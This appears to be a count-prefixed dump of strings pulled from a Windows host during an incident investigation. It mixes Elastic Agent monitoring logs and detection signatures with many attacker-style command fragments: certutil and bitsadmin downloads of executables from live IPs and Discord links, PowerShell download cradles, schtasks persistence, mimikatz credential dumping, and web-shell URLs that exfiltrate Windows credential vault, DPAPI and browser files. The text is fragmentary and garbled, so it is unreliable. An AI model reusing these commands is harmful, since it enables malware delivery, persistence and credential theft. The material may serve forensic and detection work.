+      2 {"log.level":"info","@timestamp":"2026-12-07T03:15:40.042Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\A
+      2 {"log.level":"info","@timestamp":"2026-12-07T03:11:40.056Z","message":"Non-zero metrics in the last 30s","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"otelcol.component.kind":"receiver","otelcol.signal":"logs","log":{"source":"filestream-monitoring"},"monitoring":{"dataset":{"filestream-monito
+      2 {"log.level":"info","@timestamp":"2026-12-07T03:08:40.065Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"otelcol.component.id":"filebeatreceiver/_agent-component/filestream-monitoring","log":{"source":"filestream-monitorin
+      2 {"log.level":"info","@timestamp":"2026-12-07T03:04:10.093Z","message":"Non-zero metrics in the last 30s","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.id":"filebeatreceiver/_agent-component/filestream-m
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:58:40.101Z","message":"Non-zero metrics in the last 30s","service.name":"filebeat","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"otelcol.component.kind":"receiver","log":{"source":"filestream-monitoring"},"monitoring":{"dataset":{"filestream-moni
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:57:10.104Z","message":"Non-zero metrics in the last 30s","otelcol.component.kind":"receiver","service.name":"filebeat","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":31225,"events_pipeline_filtered_total":6,"events_pipeline_total":6,"events_processed_total":6,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mea
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:56:40.104Z","message":"Non-zero metrics in the last 30s","service.name":"filebeat","log.logger":"monitoring","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:50:40.123Z","message":"Non-zero metrics in the last 30s","service.name":"filebeat","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"otelcol.component.kind":"receiver","otelcol.signal":"logs","log":{"source":"filestream-monitoring"},"monitoring":{"da
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:46:40.137Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.kind":"receiver","monitor
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:45:10.141Z","message":"Non-zero metrics in the last 30s","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":31119,"events_pipeline_filtered_total":6,"events_pipeline_total":6,"events_processed_total":6,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean":0,"median":0,"min":0,"p75":0,"p95":0,"p99":0,"p999":0,"stdd
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:42:40.150Z","message":"Non-zero metrics in the last 30s","service.name":"filebeat","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":27976,"events_pipeline_filtered_total":7,"events_pipeline_total":7,"events_processed_total":7,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean":0,"median":0,"min":0,"p75":0,"p95
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:41:40.152Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\A
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:40:10.157Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.kind":"receiver","otelcol
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:36:10.170Z","message":"Non-zero metrics in the last 30s","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.kind":"receiver","otelcol.signal":"logs","log":{"so
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:32:10.182Z","message":"Non-zero metrics in the last 30s","component":{"binary":"filebeat","dataset":"elastic_agent.filebeat","id":"filestream-monitoring","type":"filestream"},"service.name":"filebeat","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:29:40.190Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\A
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:28:10.196Z","message":"Non-zero metrics in the last 30s","log":{"source":"filestream-monitoring"},"component":{"binary":"filebeat","dataset":"elastic_agent.filebeat","id":"filestream-monitoring","type":"filestream"},"monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":42212,"events_pipeline_filtered_total":8,"events_pipelin
+      2 {"log.level":"info","@timestamp":"2026-12-07T01:22:10.408Z","message":"Non-zero metrics in the last 30s","service.name":"filebeat","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":5601,"events_pipeline_filtered_total":3,"events_pipeline_total":3,"events_processed_total":3,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean":0,"median":0,"min":0,"p75":0,"p95"
+      2 {"log.level":"info","@timestamp":"2026-12-07T00:35:40.563Z","message":"Non-zero metrics in the last 30s","otelcol.signal":"logs","service.name":"filebeat","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":42938,"events_pipeline_filtered_total":8,"events_pipeline_total":8,"events_processed_total":8,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean":0,"median
+      2 {"log.level":"info","@timestamp":"2026-12-06T23:32:10.762Z","message":"Non-zero metrics in the last 30s","service.name":"filebeat","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"otelcol.component.id":"filebeatreceiver/_agent-component/filestream-monitoring","log":{"source":"filestream-monitorin
+      2 {"log.level":"info","@timestamp":"2026-12-06T22:51:10.893Z","message":"Non-zero metrics in the last 30s","otelcol.signal":"logs","component":{"binary":"filebeat","dataset":"elastic_agent.filebeat","id":"filestream-monitoring","type":"filestream"},"monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":16581,"events_pipeline_filtered_total":5,"events_pipeline_total":5,"event
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:51:11.665Z","message":"Non-zero metrics in the last 30s","otelcol.component.id":"filebeatreceiver/_agent-component/filestream-monitoring","log":{"source":"filestream-monitoring"},"service.name":"filebeat","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":41847,"events_pipeline_filtered_total":8,"events_pipeline_total":8,
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:49:41.670Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"7aecfb10-f49a-4013-8528-ea378765efc4","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.id":"filebeatreceiver/_ag
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:47:38.594Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:29:08.653Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:28:39.399Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Repor
+      2 localstate.keyo/41/tokens.txt-NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('g/screen/screen.bmp\Web Data\Cookies
+      2 l="cmd/cecho"&sbytes&">%tmp%\oup.dat&&certutil-decode2
+      2 L"bitsadmin/transfer8
+      2 L&49":17035099110
+      2 L1025001828.2430819}}Fy
+      2 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\
+      2  .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      2 .js');schtasks/create/scminute/f/mo1/tr([system.text.encoding]::utf8.getstring($
+      2 .js');schtasks/create/scminute/f/mo1/tr(
+      2 .js');schtasks/create/mo1/scminute/tnr04orbymgin92x7/f/tr('wscript'+$env:programdata+'\
+      2 .js');schtasks/create/
+      2 .js');schtasks/
+      2 JFilebitsadmin /transferstart %temp%\vboxtray.exePasswortS
+      2 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttp
+      2 J#7\\sys\alg.exeschtasks /create /tn %s /tr %s /sc onlogon /ru "NT AUTHORITY\SYSTEM"\BK66.logConsentPromptBehaviorAdmin
+      2 I_<REDACTED-B64>.2791.2860999115.290
+      2 `IoRetryAsMiniDump() - Bug
+      2 Invoke-WebRequest -Uri '' -OutFile ''
+      2 Invoke-WebRequest -Uri ""http://3.65.2.139/read/Booking-02.exe"" -OutFile 
+      2 (?i)(?:node(?:\.exe)?\s+-e\s*(?:\\+)?['"]?.{50,}|(?:/usr/bin/|/bin/)?(?:sh|bash)\s+-c\s*(?!.*yarn\.lock).*|curl\s*.*|wget\s*.*|certutil\s*.*|powershell\s*.*|cmd(?:\.exe)?\s+/c\s*.*)
+      2 /"https://www.crowcrm.eu/adserver/docs/images/forefaceschi.php"&schtasks/create/
+      2  https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T03:03:18Z"}
+      2 https://velociraptor-client.agenticir.si/
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__NTUSER.hiv
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1122__Preferred
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1122__BK-MIZAN
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Vault__4BF4C442-9B8A-41A0-B380-DD4A704DDB28__Policy.vpol
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Vault__4BF4C442-9B8A-41A0-B380-DD4A704DDB28__EAF37DD1613D6D42430ADCF4345504EF6A30EF4F.vcrd
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Vault__4BF4C442-9B8A-41A0-B380-DD4A704DDB28__CA092D8C3FC1448CDB897BB6701A265B6EB09791.vcrd
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__SafeDelete.db-shm
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__logUploaderSettings_temp.ini
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__global.ini
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__ECSConfig.json
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__CxP.db-shm
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__LOG.old
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__LOG
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__LOCK
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__CURRENT
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__000003.log
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__MANIFEST-000001
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__LOCK
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__CURRENT
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__000003.log
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws04__AppData__Local__Microsoft__Credentials__DFBE70A7E5CC19A398EBF1B96859CE5D
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      2 HFILESTARTEXPERIENCEn@
+      2 Hb49911a4-6bdb-484d-8603-c38957334a8d
+      2 \harddiskvolumeshadowcopy.+\certutil.exe$
+      2 [h18911600,"p75":169911954810
+      2 ::FromBase64String%s*%(%s*["']%$%{([%w_]+)%}["']%s*%)
+      2 FromBase64Stringnovel by honorgoriot.controlsejectafterboot
+      2 %:%:FromBase64String%(%'
+      2 ForceLogsInMiniDump"@	
+      2 FLShell ("cmd /c certutil.exe -decodehex %temp%\wmic path win32_process call create %temp%\Trojan:O97M/Schla.A!MTB
+      2 FireEye/HackTool_MSIL_Rubeus_1
+      2 f!certutil.exe
+      2 f!bitsadmin.exe
+      2 F879911\
+      2 .exe'"schtasks/delete/tn
+      2 .exec(psowerss & "hell -w Hidden Invoke-WebRequest -UriUsers\Public\Documents\issuepolitical.ex
+      2 ).exec(powerrange & "hell -w " & protei & "den Invoke-WebRequest -Uri
+      2           Example: "root/cimv2/Win32_Process"
+      2 Example: "root/cimv2/Win32_Process"
+      2 -----)>>!encoded!certutil.exe-decode
+      2 ed=falseattributevb_customizable=trueprivatesubworkbook_open()pid=shell("cmd/ccertutil.exe-urlcache-split-f""http://192.3.194.246/ecs.exe
+      2 ebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":76,"max":2648167354800,"mean"
+      2 E|176d1b7f938c4a0e608901e09911931b
+      2 E14E564B2EEC71C5393FDF9911F8B41CC
+      2 <DownloadStringTaskAsync>b__219_2
+      2 DownloadStringTaskAsync
+      2 DownloadStringAsyncCallback
+      2 DownloadStringAsync
+      2 DMiniDumpScanMemory	
+      2 .DLL path to ANSIschtasks /Run /TN "RunAppAtStartup"[!] Failed5
+      2 d.exe/c""c:\windows\system32\bitsadmin.exe"/transfer"mmxkxkx"/download/prioritynormal"https://
+      2 D	d_rclone()
+      2 D499118E10
+      2 D218991106585.44922'
+      2 D2102503995.11718759
+      2 D11A2B4326A9911C63E05E7E
+      2 D111991154094278916
+      2 D10310250643.945312
+      2 C:\WINDOWS\system32\cmd.exe /c schtasks /create /tn "S*
+      2 /c schtasks /create /f /sc onlogon /delay 0000:00 /tn "/
+      2 cript.sleep300000cmds=wshshell.run("bitsadmin/cancelamijob",0,false)setwshshell=nothing
+      2 cript.shell")oshell.run"bitsadmin/transfer8http://195.211.191.54/imabsiungmyrdp.exe"&file,dontshowwindow,waituntilfinishedrunn.runfileclose
+      2 [Convert]::FromBase64String('<REDACTED-B64>
+      2 contentionsinuse_<REDACTED-B64>-512/224SHA-512/256BLAKE2s-256BLAKE2b-256BLAKE2b-384BLAKE2b-512statefulsetrolebindingclusterrolekube-<REDACTED-B64>:SecretName:ObjectMeta:SecretFile:SignerName:Conditions:v1.ListMeta&ConfigMap{BinaryData:VolumeMount&Container{WorkingDir:Terminated:FinishedAt:StopSignal:&Endpoints{FileKeyRef:EventSourceEventSeries&EventList{TargetWWNs:VolumeName:Repository:IntOrString
+      2 .contains("certutil"))
+      2 comsvcs.dllW
+      2 CommonInit(): MiniDump failed to initialize
+      2 collector.exe","service.version":"9.3.8"},"otelcol.signal":"logs","log":{"source":"filestream-monitoring"},"component":{"binary":"filebeat","dataset":"elastic_agent.filebeat","id":"filestream-monitoring","type":"filestream"},"service.name":"filebeat","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"
+      2 ! = "cmd.exe /c copy %windir%\\system32\\certutil)
+      2  ("cmd.exe /c certutil
+      2 cmd.exe /c certutil
+      2 ^"cmd /c certutil.exe -urlcache -split -f ""http://66.42.107.233/"" Tzhqmufsgffaolzgu.exe.exe &&f
+      2 cmd/cbitsadmin.exe/
+      2 chisel-v
+      2 chisel	
+      2 |certutilx
+      2 certutil -urlcache
+      2 !&&certutil-f-decode!
+      2 certutil.exe" -urlcache -split -fc
+      2 ("certutil.exe -urlcache -split -f 
+      2 certutil.exe -decode
+      2 certutil%.exe
+      2 certutil -decode
+      2 \certutil
+      2  certutil
+      2 CD_<REDACTED-B64>.684.3215467691.268
+      2 C_D976921998798468itoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":31311,"events_pipeline_filtered_total":6,"events_pipeline_total":6,"events_processed_total":6,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean":0,"median":0,"min":0,"p75":0,"p95":0,"p99":0,"p999":0,"stddev":0}},"messages_read_total":6,"processing_time":{"histogram":{"count":7156,"max":17044872
+      2 c!c_primitive..anguagepack_31bf3856ad364e35_10.0.26100.1_99114132cfd22ff2
+      2 /C bitsadmin /transfer myDow0
+      2 C459DF76-7545-4671-xfD-A429039911
+      2 c1139911afe6c0b1
+      2 bitsadmin /transfer 
+      2 bitsadmin /transfer
+      2 bitsadmin /SetNotifyCmdLine adobe_upd "%s" ""
+      2 bitsadmin /Resume adobe_upd
+      2  \""&bitsadmin/resume"""
+      2 bitsadmin.exe /transfer
+      2 \bitsadmin.exe
+      2 @\bitsadmin.exe"
+      2 bitsadmin.exe	
+      2 bitsadmin%.exe
+      2 bitsadmin /addfile adobe_upd c:\windows\system32\net.exe  %%temp%%\tmp.log
+      2  bitsadmin	
+      2 Behavior:Win32/OfficeTemplateInjcLaunchbitsadmin.A
+      2 bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":34,"max":5139201032500,"mean":853172217367.6471,"median":216106935850,"min":1001848200,"p75":1006697213700,"p95":4209738981175,"p99":5139201032500,"p999":5139201032500,"stddev":1295967552050.461}},"received_events_count":{"histogram":{"count":35,"max":126,"mean":5.
+      2 Bcertutil J
+      2 .bat&schtasks/create/scminute/mo1/f/tr"c:\programdata\
+      2 B7ABA099117988814FAA144EAFE725C2
+      2 B684C95BF8661E{99111
+      2 .b64&(certutil-f-decode%temp%\
+      2 a-z0-9&certutil-f-decode
+      2 AwSetMiniDumpOnlyForProcess
+      2 AwSetMiniDumpOnlyForDirectory
+      2 AwSetMiniDumpOnly
+      2 auto __cdecl winrt::impl::consume_Windows_Security_Cryptography_ICryptographicBufferStatics<struct winrt::Windows::Security::Cryptography::ICryptographicBufferStatics>::DecodeFromBase64String(const struct winrt::param::hstring &) const
+      2 apsdk::ap_MiniDumpLog
+      2 %appdata%\schtasks /create.run("cmd.exe /c timeout
+      2 "apimonitor","radare2","procdump","dbgview","de4dot"
+      2 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_en-us_e60b6045cbdbf67f
+      2 amd64_microsoft-windows-b..bitsadmin.resources_31bf3856ad364e35_en-us_1a54be848af79b87
+      2 amd64_a353ae2d597b88dcbfcf7523def2b606_31bf3856ad364e35_none_dc3e8d95a5899112
+      2 ACC730963X 612FB2BF1419DK99113
+      2 AAE0229911CD 
+      2 9desktop-assets\hashed-assets\859911-037ec5fd0cc21500.js.gz
+      2 9a632cbbf8facefe9911bdbd44fd4413
+      2 _9911x`
+      2 9911F867C38
+      2 9911d4d141
+      2 ,9911a
+      2 991142E44FA
+      2 <9.3.8"},"memstats":{"gc_next":48928082,"memory_alloc":2059911
+      2 9":186058472600,"p999":186058472600,"stddev":49911643947.29408}},"events_pipeline_published_total":8,"events_pipeline_total":8,"received_events_count":{"histogram":{"count":14,"max":9,"mean":2.7142857142857144,"median":2,"min":1,"p75":3,"p95":9,"p99":9,"p999":9,"stddev":2.312344865176949}},"received_events_total":8,"source_lag_time":{"histogram":{"count":38,"max":32293514600,"mean":6660126963.1578
+      2 )8Win32_Process"
+      2 8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":16,"max":3075061011100,"mean":334355216468.75,"median":67019162000,"min":1001848200,"p75":159829681425,"p95":3075061011100,"p99":3075061011100,"p999":3075061011100,"stddev":755343293033.965}},"received_events_count":{"histogram":{"count":17,"max":126,"mean":8.764705882352942,"median":1,"min":1,"p75":2,"p95":126,"p99":1
+      2 8DownloadStrings6?
+      2 8B9911807EBB3
+      2 8991128"/	 188777736-z(":199985385
+      2 899112
+      2 88a4cb605b39e0bd5082450b32a910250
+      2 ":7,"mean":1.1971830985915493,"median":1,"min":1,"p75":1,"p95":2.3999999999999915,"p99":7,"p999":7,"stddev":0.8820545527803497}},"source_lag_time":{"histogram":{"count":85,"max":1739496711200,"mean":43604154596.47059,"median":653434600,"min":11548300,"p75":872597100,"p95":48159777090.000015,"p99":1739496711200,"p999":1739496711200,"stddev":261312266925.07318}}}},"winlog-system_security-b8e28bec-b6
+      2 7CookieKatz(MiniDump)?\.pdb$
+      2 "73555b9911d4d14
+      2 6F0D4AE0FE9911DC6B01DB985513B88B
+      2 64329911-4150717405-3056445719-2033109410-984633417-377806
+      2 62635C381D62BF6E7699110C75B3A2
+      2 6256,"max":1704487253300,"mean":142972517804.19922,"median":4106655300,"min":14869600,"p75":6504363375,"p95":1696262520725,"p99":1703509911050,"p999B
+      2 624400,"min":3505600,"p75":5003955100,"p95":237710589550,"p99":550661479750,"p999":693579738632.5001,"stddev":101174071866.06541}},"events_pipeline_published_total":8,"events_pipeline_total":8,"received_events_count":{"histogram":{"count":1027,"max":512,"mean":58.146484375,"median":7,"min":1,"p75":30,"p95":512,"p99":512,"p999":512,"stddev":127.79167780934672}},"received_events_total":8,"source_lag
+      2  509911050
+      2 503aab399911R-d
+      2 4^%s*"?certutil
+      2 4p75":899112875
+      2 4 ntds.dit 
+      2 4MiniDumpFilter.
+      2 4A061BE99F499119b
+      2 499119C
+      2 =4314107850,"min":14869600,"p75":7231292800,"p95":1699118004225
+      2 _@42799099118da3b1
+      2 419911a
+      2 4":170350991105	
+      2 >4129911439
+      2 34700714CD102501
+      2 2.exe"privilege::debug""sekurlsa::logon
+      2 2("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordap
+      2 2AA899111F23D11
+      2 !#2898099115
+      2 263411c8-0675-41ce-9686-b305f0991130
+      2 >20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      2 2026-12-06 21:43:19 ALLOW TCP 10.10.2.13 168.63.129.16 59911 80 0 - 0 0 0 - - - SEND 3608
+      2 20261025074509Z
+      2 1 nsekurlsa_kerberosf
+      2 ??1Logcomsvcs.dll
+      2 1dc99118aec3?
+      2 ":1744218237100,"stddev":477249566743.27374}}}},"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"events_pipeline_published_total":59,"events_pipeline_total":59,"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":{"count":1022,"max":693
+      2 %(17035099110
+      2 (16991180042	
+      2 1695903904400,"p99":1703509911050,"p9
+      2 ://110.41.170.231:8000/beacon.bin.encschtasksshutdown
+      2 102502[
+      2 102501[
+      2 10.10.1.20/uploads/kyc/CUS-777777/put.AS
+      2 0rclone_webdav-'
+      2 0its-bitsadminr
+      2 0certutil.exe %temp%\ct.exe && cd /d %temp% && ct -urlcache -split -f 
+      2 01703509911050'.
+      2 01703509911050
+      2 ^01699118004225
+      2 $P59911-037ec5fd0cc2150
+      2 $n", [Convert]::FromBase64String(	P
+      2 $MiniDumpW%
+      2 $6}Shttps://velociraptor-client.agenticir.si/reader
+      2 $3999118400
+      2 $2451049911iY
+      1 \zz9911
+      1 z!#NRI:ARTEXSqlProbe.A
+      1 Z@MiniDumpWriteDump
+      1 zl("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1015550142734159955/1016204043674210314/
+      1 .zip"-c"%temp%"config.b64&&certutil-decode-f"%temp%\config.b64
